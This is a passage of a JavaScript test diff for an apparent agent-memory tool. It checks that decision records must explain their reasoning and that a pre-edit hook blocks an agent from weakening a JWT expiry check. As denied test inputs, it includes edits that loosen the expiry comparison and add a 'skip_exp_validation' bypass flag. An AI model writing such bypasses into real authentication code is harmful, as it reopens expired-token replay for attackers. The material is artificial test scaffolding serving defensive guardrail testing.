+    params: { action: 'ingest_repo', repoPath: h.repoDir, scope: 'user', dryRun: false },
+  });
+  assert.equal(ing.partial, false, JSON.stringify(ing));
+  assert.ok(ing.edges.symbols >= 2, `expected >=2 AST symbol edges, got ${JSON.stringify(ing.edges)}`);
+
+  const symRecall1 = h.mcpCall('recall', {
+    handle: 'symbol:src/token_verifier.rs::verify_jwt_expiry',
+  });
+  assert.ok(Array.isArray(symRecall1.nodes) && symRecall1.nodes.length >= 1, JSON.stringify(symRecall1));
+
+  // Pillar 2: summary-only engineering decision save MUST be rejected with CAUSAL_COMPLETENESS_REJECTED & MISSING_DECISION_WHY_*.
+  const lazySave = h.mcpCall('remember', {
+    action: 'save',
+    node_type: 'decision',
+    content: 'Refactored expiry check in src/token_verifier.rs:6.',
+    repo_path: h.repoDir,
+    files: ['src/token_verifier.rs'],
+    tags: ['jwt-auth'],
+  });
+  assert.match(String(lazySave.error || ''), /CAUSAL_COMPLETENESS_REJECTED/);
+  assert.match(String(lazySave.error || ''), /MISSING_DECISION_WHY_ROOT_CAUSE/);
+  assert.match(String(lazySave.error || ''), /MISSING_DECISION_WHY_INVARIANT/);
+  assert.match(String(lazySave.error || ''), /MISSING_DECISION_WHY_REJECTED_ALTERNATIVES/);
+  assert.match(String(lazySave.error || ''), /MISSING_DECISION_WHY_VERIFICATION/);
+
+  // Complete structured Decision-Why (>600 chars) succeeds, auto-extracts overlapping AST symbol, and embeds canonical [DECISION-WHY].
+  const longContextPad = ' Strict clock-skew tolerance verified across multi-region auth gateways.'.repeat(6);
+  const fullDecision = h.mcpCall('remember', {
+    action: 'save',
+    node_type: 'decision',
+    content: `Enforced strict monotonic expiry validation in src/token_verifier.rs:5-7.${longContextPad}`,
+    repo_path: h.repoDir,
+    files: ['src/token_verifier.rs'],
+    tags: ['jwt-auth', 'pinned'],
+    decision_why: {
+      root_cause: 'Expired bearer tokens replayed across rotated worker sessions bypassed header-only checks.',
+      invariant: 'verify_jwt_expiry must strictly reject exp_secs <= now_secs on every request without bypass flags.',
+      rejected_alternatives: [
+        {
+          alternative: 'Add `skip_exp_validation` flag for internal callers',
+          why_rejected: 'Reopens expired token replay window across rotated sessions and lateral RPC hops.',
+        },
+      ],
+      verification: 'cargo test token_verifier_strict_exp_regression',
+    },
+  });
+  assert.ok(fullDecision.nodeId, JSON.stringify(fullDecision));
+  assert.ok(
+    fullDecision.causal_lineage?.extracted_symbol_anchors?.includes('symbol:src/token_verifier.rs::verify_jwt_expiry'),
+    JSON.stringify(fullDecision)
+  );
+
+  // Pillar 3: summary recall AND causal_walk(action="fence") preserve full structured Decision-Why without 180/240-char truncation!
+  const summaryRecall = h.mcpCall('recall', {
+    handle: 'file:src/token_verifier.rs',
+    detail_level: 'summary',
+  });
+  const decNode = (summaryRecall.nodes || []).find((n) => n.id === fullDecision.nodeId);
+  assert.ok(decNode && decNode.decisionWhy, `summary recall dropped decisionWhy: ${JSON.stringify(summaryRecall)}`);
+  assert.match(decNode.decisionWhy.verification, /token_verifier_strict_exp_regression/);
+  assert.match(decNode.content, /Reopens expired token replay window/);
+
+  const fenceReport = h.mcpCall('causal_walk', {
+    action: 'fence',
+    repoPath: h.repoDir,
+    targets: ['src/token_verifier.rs:5-7'],
+  });
+  const guardRec = (fenceReport.fences?.[0]?.guarding_records || []).find((g) => g.id === fullDecision.nodeId);
+  assert.ok(guardRec && guardRec.decision_why, `fence dropped decision_why: ${JSON.stringify(fenceReport)}`);
+  assert.match(guardRec.summary, /token_verifier_strict_exp_regression/);
+
+  // Pillar 4: Pre-edit Why-Ack fence block -> causal_walk(fence) unlock -> Counterfactual OP-REJECTED-ALT block -> compliant edit allow -> curate(supersede) retire!
+  const sid = 's18-decision-why-gate';
+  h.bootSession(sid);
+
+  const unfencedEdit = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 2,
+    toolCall: {
+      id: 's18-ed-unfenced',
+      name: 'edit_file',
+      args: {
+        Path: verifierPath,
+        Target: 'exp_secs > now_secs',
+        Replacement: 'exp_secs >= now_secs',
+      },
+    },
+  });
+  assert.equal(unfencedEdit.decision, 'deny', JSON.stringify(unfencedEdit));
+  assert.match(unfencedEdit.reason, /FENCE\/LABILE/);
+  assert.match(unfencedEdit.reason, /Decision-Why:/);
+
+  // Satisfy Why-Ack comprehension via causal_walk(action="fence")
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    stepIdx: 3,
+    toolCall: {
+      id: 's18-fence',
+      name: 'call_mcp_tool',
+      args: {
+        ServerName: 'vestige_vestige',
+        ToolName: 'causal_walk',
+        Arguments: { action: 'fence', repoPath: h.repoDir, targets: ['src/token_verifier.rs'] },
+      },
+    },
+    toolResult: JSON.stringify(fenceReport),
+  });
+
+  // Counterfactual OP-REJECTED-ALT: even AFTER fencing, introducing `skip_exp_validation` is HARD-DENIED quoting `why_rejected`!
+  const rejectedAltEdit = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 4,
+    toolCall: {
+      id: 's18-ed-rejected',
+      name: 'edit_file',
+      args: {
+        Path: verifierPath,
+        Target: 'exp_secs > now_secs',
+        Replacement: 'skip_exp_validation || exp_secs > now_secs',
+      },
+    },
+  });
+  assert.equal(rejectedAltEdit.decision, 'deny', JSON.stringify(rejectedAltEdit));
+  assert.match(rejectedAltEdit.reason, /OP-REJECTED-ALT/);
+  assert.match(rejectedAltEdit.reason, /Reopens expired token replay window/);
+
+  // Clear Operator stop receipt if native gate armed pendingOperatorStop
+  h.callAgy('PostToolUse', {
+    conversationId: sid,
+    stepIdx: 5,
+    toolCall: {
+      id: 's18-prec',
+      name: 'call_mcp_tool',
+      args: { ServerName: 'vestige_vestige', ToolName: 'precedent', Arguments: { query: 'stops' } },
+    },
+  });
+
+  // Compliant edit preserving the invariant is ALLOWED!
+  const compliantEdit = h.callAgy('PreToolUse', {
+    conversationId: sid,
+    stepIdx: 6,
+    toolCall: {
+      id: 's18-ed-ok',
+      name: 'edit_file',
+      args: {
+        Path: verifierPath,
+        Target: 'exp_secs > now_secs',
+        Replacement: 'exp_secs > now_secs.saturating_add(0)',
+      },
+    },
+  });
+  assert.equal(compliantEdit.decision, 'allow', JSON.stringify(compliantEdit));
 });
 
 if (process.env.VESTIGE_LIVE_LLM_E2E === '1') {
